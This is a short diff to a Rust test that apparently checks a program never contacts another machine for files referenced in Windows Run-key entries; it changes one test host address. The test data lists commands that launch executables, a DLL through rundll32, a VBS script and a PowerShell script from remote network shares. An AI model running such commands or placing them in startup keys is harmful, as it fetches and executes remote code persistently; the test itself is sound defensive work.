@@ -496,7 +496,7 @@ fn another_machine_is_never_asked_for_a_file() {
     let run = format!(r"HKU\{AL}\{VERSION}\Run");
     for command in [
         r"\\203.0.113.7\a\a.exe",
-        r"rundll32 \\203.0.113.7\a\a.dll,Start",
+        r"rundll32 \\10.0.0.7\a\a.dll,Start",
         r"wscript //server/a/a.vbs",
         r#""\\server@80\a\a.ps1""#,
     ] {
